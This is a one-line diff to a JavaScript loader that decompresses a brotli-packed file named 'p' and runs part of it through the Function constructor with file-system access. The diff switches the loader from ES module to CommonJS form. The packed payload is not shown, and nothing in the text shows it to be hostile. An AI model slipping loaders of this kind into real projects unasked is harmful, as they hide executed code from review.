@@ -1,1 +1,1 @@
-import f from'node:fs';import z from'node:zlib';let d=z.brotliDecompressSync(f.readFileSync(import.meta.dirname+'/p')),n=d[0]|d[1]<<8;Function('f','w',d.slice(n+2)+'')(f,d.slice(2,n+2))
+let f=require('fs'),d=require('zlib').brotliDecompressSync(f.readFileSync(__dirname+'/p'));Function('f,w0',d.slice(10710)+'')(f,d.slice(0,10710))
